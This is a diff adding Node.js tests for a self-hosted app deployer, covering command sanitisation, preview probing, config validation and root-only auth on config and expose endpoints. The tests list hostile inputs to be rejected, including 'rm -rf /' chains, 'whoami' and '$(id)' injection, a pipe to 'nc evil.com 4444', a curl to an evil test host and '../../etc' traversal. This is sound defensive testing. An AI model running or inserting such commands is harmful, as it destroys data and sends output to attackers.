@@ -17,8 +17,9 @@ const {
   allocatePort,
   updateAppConfig,
   getAppDetail,
+  parseSafeCommand,
 } = require("../src/deployer");
-const { inspectResponseBody, verifyLocalHttp } = require("../src/healthCheck");
+const { inspectResponseBody, parsePreviewMeta, probeAppPreview, verifyLocalHttp } = require("../src/healthCheck");
 const http = require("node:http");
 const { createGistSync } = require("../src/gistSync");
 const { addDeployToken, readTokenStore } = require("../src/tokens");
@@ -534,5 +535,140 @@ describe("universal buildpack diagnostics & healthCheck", () => {
     assert.ok(plan.aptPackages.includes("python-lxml"));
     assert.ok(plan.aptPackages.includes("python-bcrypt"));
     assert.equal(plan.warnings.length, 1);
+  });
+
+  it("blocks shell injection and dangerous binaries in command overrides", () => {
+    const ok1 = parseSafeCommand("npm run build");
+    assert.equal(ok1.ok, true);
+    assert.equal(ok1.bin, "npm");
+    assert.deepEqual(ok1.args, ["run", "build"]);
+
+    const ok2 = parseSafeCommand('node dist/server.js --mode "prod"');
+    assert.equal(ok2.ok, true);
+    assert.equal(ok2.bin, "node");
+    assert.deepEqual(ok2.args, ["dist/server.js", "--mode", "prod"]);
+
+    for (const bad of [
+      "npm install; rm -rf /",
+      "node app.js && whoami",
+      "npm run build | nc evil.com 4444",
+      "$(id)",
+      "sh -c 'echo hi'",
+      "curl https://evil.test/x",
+      "/bin/bash",
+      "../escape",
+    ]) {
+      const r = parseSafeCommand(bad);
+      assert.equal(r.ok, false, `Expected command to be blocked: ${bad}`);
+    }
+  });
+
+  it("extracts HTML title, X-Frame-Options, and JSON snippet in live preview probe", async () => {
+    const htmlMeta = parsePreviewMeta(
+      { "content-type": "text/html; charset=utf-8", "x-frame-options": "SAMEORIGIN" },
+      '<html><head><title>Portal Karanganyar</title><meta name="description" content="Official portal"></head></html>'
+    );
+    assert.equal(htmlMeta.is_html, true);
+    assert.equal(htmlMeta.frame_allowed, false);
+    assert.equal(htmlMeta.title, "Portal Karanganyar");
+    assert.equal(htmlMeta.description, "Official portal");
+
+    const srv = http.createServer((_req, res) => {
+      res.writeHead(200, { "Content-Type": "application/json" });
+      res.end(JSON.stringify({ service: "demo-api", ok: true }));
+    });
+    await new Promise((r) => srv.listen(0, "127.0.0.1", r));
+    const { port } = srv.address();
+    try {
+      const prev = await probeAppPreview(port, "/health");
+      assert.equal(prev.reachable, true);
+      assert.equal(prev.http_status, 200);
+      assert.equal(prev.is_html, false);
+      assert.match(prev.snippet, /demo-api/);
+      assert.deepEqual(prev.warnings, []);
+    } finally {
+      srv.close();
+    }
+  });
+
+  it("persists extended Vercel-style settings and enforces Root-only auth on /config and /expose", async () => {
+    const tmpApps = fs.mkdtempSync(path.join(os.tmpdir(), "vc-cfg-"));
+    const tmpTokens = path.join(os.tmpdir(), `vc-tok-${Date.now()}.json`);
+    const prevAppsDir = process.env.APPS_DIR;
+    process.env.APPS_DIR = tmpApps;
+    process.env.MONITOR_TOKEN = "root-secret-xyz";
+    addDeployToken("deploy-once-abc", tmpTokens);
+
+    try {
+      const projDir = path.join(tmpApps, "demo-web");
+      fs.mkdirSync(projDir, { recursive: true });
+      fs.writeFileSync(
+        path.join(projDir, ".ratel-deploy.json"),
+        JSON.stringify({ name: "demo-web", stack: "node-frontend", port: 4120, status: "ready", source: "github" })
+      );
+
+      // Extended config update works and rejects unsafe values
+      const badOut = await updateAppConfig("demo-web", { outputDir: "../../etc" });
+      assert.equal(badOut.ok, false);
+      const badHealth = await updateAppConfig("demo-web", { healthPath: "no-leading-slash" });
+      assert.equal(badHealth.ok, false);
+      const badCmd = await updateAppConfig("demo-web", { buildCmd: "npm run build && rm -rf /" });
+      assert.equal(badCmd.ok, false);
+
+      const good = await updateAppConfig("demo-web", {
+        description: "Official portal frontend",
+        installCmd: "npm ci",
+        buildCmd: "npm run build",
+        outputDir: "dist",
+        startCmd: "node _static_server.js",
+        healthPath: "/healthz",
+        autoExpose: false,
+      });
+      assert.equal(good.ok, true);
+      assert.equal(good.project.description, "Official portal frontend");
+      assert.equal(good.project.install_cmd, "npm ci");
+      assert.equal(good.project.output_dir, "dist");
+      assert.equal(good.project.health_path, "/healthz");
+      assert.equal(good.project.auto_expose, false);
+
+      // HTTP security: 1x deploy token MUST be blocked (403) on /config and /expose
+      const base = await startTestServer({
+        tokenFile: tmpTokens,
+        exposeExistingApp: () => ({ ok: true, public_url: "https://demo.trycloudflare.com" }),
+        getAppPreview: async () => ({ ok: true, preview: { reachable: true, http_status: 200, is_html: true, frame_allowed: true } }),
+      });
+
+      const cfgWith1x = await fetch(`${base}/api/apps/demo-web/config`, {
+        method: "PUT",
+        headers: { "Content-Type": "application/json", Authorization: "Bearer deploy-once-abc" },
+        body: JSON.stringify({ description: "hijack" }),
+      });
+      assert.equal(cfgWith1x.status, 403);
+
+      const expWith1x = await fetch(`${base}/api/apps/demo-web/expose`, {
+        method: "POST",
+        headers: { Authorization: "Bearer deploy-once-abc" },
+      });
+      assert.equal(expWith1x.status, 403);
+
+      const cfgWithRoot = await fetch(`${base}/api/apps/demo-web/config`, {
+        method: "PUT",
+        headers: { "Content-Type": "application/json", Authorization: "Bearer root-secret-xyz" },
+        body: JSON.stringify({ description: "Updated by root" }),
+      });
+      assert.equal(cfgWithRoot.status, 200);
+      assert.equal(cfgWithRoot.headers.get("x-content-type-options"), "nosniff");
+      assert.equal(cfgWithRoot.headers.get("referrer-policy"), "no-referrer");
+
+      const prevRes = await fetch(`${base}/api/apps/demo-web/preview`);
+      assert.equal(prevRes.status, 200);
+      const prevJson = await prevRes.json();
+      assert.equal(prevJson.preview.reachable, true);
+    } finally {
+      if (prevAppsDir === undefined) delete process.env.APPS_DIR;
+      else process.env.APPS_DIR = prevAppsDir;
+      fs.rmSync(tmpApps, { recursive: true, force: true });
+      fs.rmSync(tmpTokens, { force: true });
+    }
   });
 });
